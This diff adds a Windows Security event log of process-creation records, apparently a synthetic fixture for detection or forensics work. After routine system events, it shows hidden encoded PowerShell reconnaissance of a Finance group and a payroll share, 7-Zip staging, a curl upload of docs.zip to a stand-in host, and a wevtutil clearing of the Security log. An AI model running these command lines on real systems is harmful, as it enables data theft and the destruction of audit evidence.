@@ -1,0 +1,431 @@
+Event[0]:
+  Log Name: Security
+  Source: Microsoft-Windows-Security-Auditing
+  Date: 2026-01-05T20:00:03.0310000Z
+  Event ID: 4688
+  Task: Process Creation
+  Level: Information
+  Keyword: Audit Success
+  Computer: FIN-WS-07.corp.example
+  Description:
+A new process has been created.
+
+Creator Subject:
+	Security ID:		S-1-5-18
+	Account Name:		FIN-WS-07$
+	Account Domain:		CORP
+	Logon ID:		0x3E7
+
+Process Information:
+	New Process ID:		0x1a00
+	New Process Name:	C:\Windows\System32\taskhostw.exe
+	Creator Process Name:	C:\Windows\System32\svchost.exe
+	Process Command Line:	taskhostw.exe
+
+Event[1]:
+  Log Name: Security
+  Source: Microsoft-Windows-Security-Auditing
+  Date: 2026-01-05T20:15:00.9500000Z
+  Event ID: 4688
+  Task: Process Creation
+  Level: Information
+  Keyword: Audit Success
+  Computer: FIN-WS-07.corp.example
+  Description:
+A new process has been created.
+
+Creator Subject:
+	Security ID:		S-1-5-18
+	Account Name:		FIN-WS-07$
+	Account Domain:		CORP
+	Logon ID:		0x3E7
+
+Process Information:
+	New Process ID:		0x1a94
+	New Process Name:	C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+	Creator Process Name:	C:\Program Files\MonitorAgent\agent.exe
+	Process Command Line:	powershell.exe -NonInteractive -ExecutionPolicy Bypass -EncodedCommand RwBlAHQALQBDAGkAbQBJAG4AcwB0AGEAbgBjAGUAIABXAGkAbgAzADIAXwBMAG8AZwBpAGMAYQBsAEQAaQBzAGsAIAB8ACAAUwBlAGwAZQBjAHQALQBPAGIAagBlAGMAdAAgAEQAZQB2AGkAYwBlAEkARAAsAEYAcgBlAGUAUwBwAGEAYwBlACAAfAAgAEMAbwBuAHYAZQByAHQAVABvAC0ASgBzAG8AbgA=
+
+Event[2]:
+  Log Name: Security
+  Source: Microsoft-Windows-Security-Auditing
+  Date: 2026-01-05T20:31:44.8690000Z
+  Event ID: 4688
+  Task: Process Creation
+  Level: Information
+  Keyword: Audit Success
+  Computer: FIN-WS-07.corp.example
+  Description:
+A new process has been created.
+
+Creator Subject:
+	Security ID:		S-1-5-18
+	Account Name:		FIN-WS-07$
+	Account Domain:		CORP
+	Logon ID:		0x3E7
+
+Process Information:
+	New Process ID:		0x1b28
+	New Process Name:	C:\Windows\System32\SearchProtocolHost.exe
+	Creator Process Name:	C:\Windows\System32\SearchIndexer.exe
+	Process Command Line:	SearchProtocolHost.exe Global_UsGthrFltPipeMssGthrPipe_S-1-5-18
+
+Event[3]:
+  Log Name: Security
+  Source: Microsoft-Windows-Security-Auditing
+  Date: 2026-01-05T21:15:00.7880000Z
+  Event ID: 4688
+  Task: Process Creation
+  Level: Information
+  Keyword: Audit Success
+  Computer: FIN-WS-07.corp.example
+  Description:
+A new process has been created.
+
+Creator Subject:
+	Security ID:		S-1-5-18
+	Account Name:		FIN-WS-07$
+	Account Domain:		CORP
+	Logon ID:		0x3E7
+
+Process Information:
+	New Process ID:		0x1bbc
+	New Process Name:	C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+	Creator Process Name:	C:\Program Files\MonitorAgent\agent.exe
+	Process Command Line:	powershell.exe -NonInteractive -ExecutionPolicy Bypass -EncodedCommand RwBlAHQALQBDAGkAbQBJAG4AcwB0AGEAbgBjAGUAIABXAGkAbgAzADIAXwBMAG8AZwBpAGMAYQBsAEQAaQBzAGsAIAB8ACAAUwBlAGwAZQBjAHQALQBPAGIAagBlAGMAdAAgAEQAZQB2AGkAYwBlAEkARAAsAEYAcgBlAGUAUwBwAGEAYwBlACAAfAAgAEMAbwBuAHYAZQByAHQAVABvAC0ASgBzAG8AbgA=
+
+Event[4]:
+  Log Name: Security
+  Source: Microsoft-Windows-Security-Auditing
+  Date: 2026-01-05T22:15:00.7070000Z
+  Event ID: 4688
+  Task: Process Creation
+  Level: Information
+  Keyword: Audit Success
+  Computer: FIN-WS-07.corp.example
+  Description:
+A new process has been created.
+
+Creator Subject:
+	Security ID:		S-1-5-18
+	Account Name:		FIN-WS-07$
+	Account Domain:		CORP
+	Logon ID:		0x3E7
+
+Process Information:
+	New Process ID:		0x1c50
+	New Process Name:	C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+	Creator Process Name:	C:\Program Files\MonitorAgent\agent.exe
+	Process Command Line:	powershell.exe -NonInteractive -ExecutionPolicy Bypass -EncodedCommand RwBlAHQALQBDAGkAbQBJAG4AcwB0AGEAbgBjAGUAIABXAGkAbgAzADIAXwBMAG8AZwBpAGMAYQBsAEQAaQBzAGsAIAB8ACAAUwBlAGwAZQBjAHQALQBPAGIAagBlAGMAdAAgAEQAZQB2AGkAYwBlAEkARAAsAEYAcgBlAGUAUwBwAGEAYwBlACAAfAAgAEMAbwBuAHYAZQByAHQAVABvAC0ASgBzAG8AbgA=
+
+Event[5]:
+  Log Name: Security
+  Source: Microsoft-Windows-Security-Auditing
+  Date: 2026-01-05T23:15:00.6260000Z
+  Event ID: 4688
+  Task: Process Creation
+  Level: Information
+  Keyword: Audit Success
+  Computer: FIN-WS-07.corp.example
+  Description:
+A new process has been created.
+
+Creator Subject:
+	Security ID:		S-1-5-18
+	Account Name:		FIN-WS-07$
+	Account Domain:		CORP
+	Logon ID:		0x3E7
+
+Process Information:
+	New Process ID:		0x1ce4
+	New Process Name:	C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+	Creator Process Name:	C:\Program Files\MonitorAgent\agent.exe
+	Process Command Line:	powershell.exe -NonInteractive -ExecutionPolicy Bypass -EncodedCommand RwBlAHQALQBDAGkAbQBJAG4AcwB0AGEAbgBjAGUAIABXAGkAbgAzADIAXwBMAG8AZwBpAGMAYQBsAEQAaQBzAGsAIAB8ACAAUwBlAGwAZQBjAHQALQBPAGIAagBlAGMAdAAgAEQAZQB2AGkAYwBlAEkARAAsAEYAcgBlAGUAUwBwAGEAYwBlACAAfAAgAEMAbwBuAHYAZQByAHQAVABvAC0ASgBzAG8AbgA=
+
+Event[6]:
+  Log Name: Security
+  Source: Microsoft-Windows-Security-Auditing
+  Date: 2026-01-05T23:21:34.5450000Z
+  Event ID: 4688
+  Task: Process Creation
+  Level: Information
+  Keyword: Audit Success
+  Computer: FIN-WS-07.corp.example
+  Description:
+A new process has been created.
+
+Creator Subject:
+	Security ID:		S-1-5-21-3623811015-3361044348-30300820-1147
+	Account Name:		j.wambua
+	Account Domain:		CORP
+	Logon ID:		0x5E3A91C
+
+Process Information:
+	New Process ID:		0x1d78
+	New Process Name:	C:\Windows\System32\userinit.exe
+	Creator Process Name:	C:\Windows\System32\winlogon.exe
+	Process Command Line:	C:\Windows\System32\userinit.exe
+
+Event[7]:
+  Log Name: Security
+  Source: Microsoft-Windows-Security-Auditing
+  Date: 2026-01-05T23:21:35.4640000Z
+  Event ID: 4688
+  Task: Process Creation
+  Level: Information
+  Keyword: Audit Success
+  Computer: FIN-WS-07.corp.example
+  Description:
+A new process has been created.
+
+Creator Subject:
+	Security ID:		S-1-5-21-3623811015-3361044348-30300820-1147
+	Account Name:		j.wambua
+	Account Domain:		CORP
+	Logon ID:		0x5E3A91C
+
+Process Information:
+	New Process ID:		0x1e0c
+	New Process Name:	C:\Windows\explorer.exe
+	Creator Process Name:	C:\Windows\System32\userinit.exe
+	Process Command Line:	C:\Windows\Explorer.EXE
+
+Event[8]:
+  Log Name: Security
+  Source: Microsoft-Windows-Security-Auditing
+  Date: 2026-01-05T23:22:10.3830000Z
+  Event ID: 4688
+  Task: Process Creation
+  Level: Information
+  Keyword: Audit Success
+  Computer: FIN-WS-07.corp.example
+  Description:
+A new process has been created.
+
+Creator Subject:
+	Security ID:		S-1-5-21-3623811015-3361044348-30300820-1147
+	Account Name:		j.wambua
+	Account Domain:		CORP
+	Logon ID:		0x5E3A91C
+
+Process Information:
+	New Process ID:		0x1ea0
+	New Process Name:	C:\Program Files (x86)\Microsoft\Edge\Application\msedge.exe
+	Creator Process Name:	C:\Windows\explorer.exe
+	Process Command Line:	"msedge.exe" --no-startup-window --win-session-start
+
+Event[9]:
+  Log Name: Security
+  Source: Microsoft-Windows-Security-Auditing
+  Date: 2026-01-05T23:29:10.3020000Z
+  Event ID: 4688
+  Task: Process Creation
+  Level: Information
+  Keyword: Audit Success
+  Computer: FIN-WS-07.corp.example
+  Description:
+A new process has been created.
+
+Creator Subject:
+	Security ID:		S-1-5-21-3623811015-3361044348-30300820-1147
+	Account Name:		j.wambua
+	Account Domain:		CORP
+	Logon ID:		0x5E3A91C
+
+Process Information:
+	New Process ID:		0x1f34
+	New Process Name:	C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+	Creator Process Name:	C:\Windows\explorer.exe
+	Process Command Line:	powershell.exe -NoP -W Hidden -Enc dwBoAG8AYQBtAGkAIAAvAGcAcgBvAHUAcABzADsAIABuAGUAdAAgAGcAcgBvAHUAcAAgACIARgBpAG4AYQBuAGMAZQAiACAALwBkAG8AbQBhAGkAbgA7ACAARwBlAHQALQBDAGgAaQBsAGQASQB0AGUAbQAgAFwAXABGAEkATgAtAFMAUgBWAC0AMAAyAFwAUABhAHkAcgBvAGwAbAAkACAALQBSAGUAYwB1AHIAcwBlACAAfAAgAFMAZQBsAGUAYwB0AC0ATwBiAGoAZQBjAHQAIABGAHUAbABsAE4AYQBtAGUALABMAGUAbgBnAHQAaAA=
+
+Event[10]:
+  Log Name: Security
+  Source: Microsoft-Windows-Security-Auditing
+  Date: 2026-01-05T23:29:11.2210000Z
+  Event ID: 4688
+  Task: Process Creation
+  Level: Information
+  Keyword: Audit Success
+  Computer: FIN-WS-07.corp.example
+  Description:
+A new process has been created.
+
+Creator Subject:
+	Security ID:		S-1-5-21-3623811015-3361044348-30300820-1147
+	Account Name:		j.wambua
+	Account Domain:		CORP
+	Logon ID:		0x5E3A91C
+
+Process Information:
+	New Process ID:		0x1fc8
+	New Process Name:	C:\Windows\System32\whoami.exe
+	Creator Process Name:	C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+	Process Command Line:	"C:\Windows\system32\whoami.exe" /groups
+
+Event[11]:
+  Log Name: Security
+  Source: Microsoft-Windows-Security-Auditing
+  Date: 2026-01-05T23:29:12.1400000Z
+  Event ID: 4688
+  Task: Process Creation
+  Level: Information
+  Keyword: Audit Success
+  Computer: FIN-WS-07.corp.example
+  Description:
+A new process has been created.
+
+Creator Subject:
+	Security ID:		S-1-5-21-3623811015-3361044348-30300820-1147
+	Account Name:		j.wambua
+	Account Domain:		CORP
+	Logon ID:		0x5E3A91C
+
+Process Information:
+	New Process ID:		0x205c
+	New Process Name:	C:\Windows\System32\net.exe
+	Creator Process Name:	C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+	Process Command Line:	"C:\Windows\system32\net.exe" group Finance /domain
+
+Event[12]:
+  Log Name: Security
+  Source: Microsoft-Windows-Security-Auditing
+  Date: 2026-01-05T23:30:58.0590000Z
+  Event ID: 4688
+  Task: Process Creation
+  Level: Information
+  Keyword: Audit Success
+  Computer: FIN-WS-07.corp.example
+  Description:
+A new process has been created.
+
+Creator Subject:
+	Security ID:		S-1-5-18
+	Account Name:		FIN-WS-07$
+	Account Domain:		CORP
+	Logon ID:		0x3E7
+
+Process Information:
+	New Process ID:		0x20f0
+	New Process Name:	C:\Windows\System32\wuauclt.exe
+	Creator Process Name:	C:\Windows\System32\svchost.exe
+	Process Command Line:	wuauclt.exe /RunHandlerComServer
+
+Event[13]:
+  Log Name: Security
+  Source: Microsoft-Windows-Security-Auditing
+  Date: 2026-01-05T23:34:05.9780000Z
+  Event ID: 4688
+  Task: Process Creation
+  Level: Information
+  Keyword: Audit Success
+  Computer: FIN-WS-07.corp.example
+  Description:
+A new process has been created.
+
+Creator Subject:
+	Security ID:		S-1-5-21-3623811015-3361044348-30300820-1147
+	Account Name:		j.wambua
+	Account Domain:		CORP
+	Logon ID:		0x5E3A91C
+
+Process Information:
+	New Process ID:		0x2184
+	New Process Name:	C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+	Creator Process Name:	C:\Windows\explorer.exe
+	Process Command Line:	powershell.exe -w hidden -e cABvAHcAZQByAHMAaABlAGwAbAAuAGUAeABlACAALQBOAG8AUAAgAC0ARQBuAGMAbwBkAGUAZABDAG8AbQBtAGEAbgBkACAAUQB3AEIAdgBBAEgAQQBBAGUAUQBBAHQAQQBFAGsAQQBkAEEAQgBsAEEARwAwAEEASQBBAEIAYwBBAEYAdwBBAFIAZwBCAEoAQQBFADQAQQBMAFEAQgBUAEEARgBJAEEAVgBnAEEAdABBAEQAQQBBAE0AZwBCAGMAQQBGAEEAQQBZAFEAQgA1AEEASABJAEEAYgB3AEIAcwBBAEcAdwBBAEoAQQBCAGMAQQBEAEkAQQBNAEEAQQB5AEEARABVAEEASQBBAEIARABBAEQAbwBBAFgAQQBCAFYAQQBIAE0AQQBaAFEAQgB5AEEASABNAEEAWABBAEIAUQBBAEgAVQBBAFkAZwBCAHMAQQBHAGsAQQBZAHcAQgBjAEEASABRAEEAYgBRAEIAdwBBAEMAQQBBAEwAUQBCAFMAQQBHAFUAQQBZAHcAQgAxAEEASABJAEEAYwB3AEIAbABBAEEAPQA9AA==
+
+Event[14]:
+  Log Name: Security
+  Source: Microsoft-Windows-Security-Auditing
+  Date: 2026-01-05T23:38:09.8970000Z
+  Event ID: 4688
+  Task: Process Creation
+  Level: Information
+  Keyword: Audit Success
+  Computer: FIN-WS-07.corp.example
+  Description:
+A new process has been created.
+
+Creator Subject:
+	Security ID:		S-1-5-21-3623811015-3361044348-30300820-1147
+	Account Name:		j.wambua
+	Account Domain:		CORP
+	Logon ID:		0x5E3A91C
+
+Process Information:
+	New Process ID:		0x2218
+	New Process Name:	C:\Program Files\7-Zip\7z.exe
+	Creator Process Name:	C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+	Process Command Line:	7z.exe a -tzip C:\Users\Public\docs.zip C:\Users\Public\tmp\*
+
+Event[15]:
+  Log Name: Security
+  Source: Microsoft-Windows-Security-Auditing
+  Date: 2026-01-05T23:51:40.8160000Z
+  Event ID: 4688
+  Task: Process Creation
+  Level: Information
+  Keyword: Audit Success
+  Computer: FIN-WS-07.corp.example
+  Description:
+A new process has been created.
+
+Creator Subject:
+	Security ID:		S-1-5-21-3623811015-3361044348-30300820-1147
+	Account Name:		j.wambua
+	Account Domain:		CORP
+	Logon ID:		0x5E3A91C
+
+Process Information:
+	New Process ID:		0x22ac
+	New Process Name:	C:\Windows\System32\curl.exe
+	Creator Process Name:	C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+	Process Command Line:	curl.exe https://files.cloud-drop.example/
+
+Event[16]:
+  Log Name: Security
+  Source: Microsoft-Windows-Security-Auditing
+  Date: 2026-01-05T23:52:19.7350000Z
+  Event ID: 4688
+  Task: Process Creation
+  Level: Information
+  Keyword: Audit Success
+  Computer: FIN-WS-07.corp.example
+  Description:
+A new process has been created.
+
+Creator Subject:
+	Security ID:		S-1-5-21-3623811015-3361044348-30300820-1147
+	Account Name:		j.wambua
+	Account Domain:		CORP
+	Logon ID:		0x5E3A91C
+
+Process Information:
+	New Process ID:		0x2340
+	New Process Name:	C:\Windows\System32\curl.exe
+	Creator Process Name:	C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+	Process Command Line:	curl.exe -F file=@C:\Users\Public\docs.zip https://files.cloud-drop.example/upload
+
+Event[17]:
+  Log Name: Security
+  Source: Microsoft-Windows-Security-Auditing
+  Date: 2026-01-06T00:05:27.6540000Z
+  Event ID: 4688
+  Task: Process Creation
+  Level: Information
+  Keyword: Audit Success
+  Computer: FIN-WS-07.corp.example
+  Description:
+A new process has been created.
+
+Creator Subject:
+	Security ID:		S-1-5-21-3623811015-3361044348-30300820-1147
+	Account Name:		j.wambua
+	Account Domain:		CORP
+	Logon ID:		0x5E3A8F7
+
+Process Information:
+	New Process ID:		0x23d4
+	New Process Name:	C:\Windows\System32\wevtutil.exe
+	Creator Process Name:	C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+	Process Command Line:	wevtutil.exe cl Security
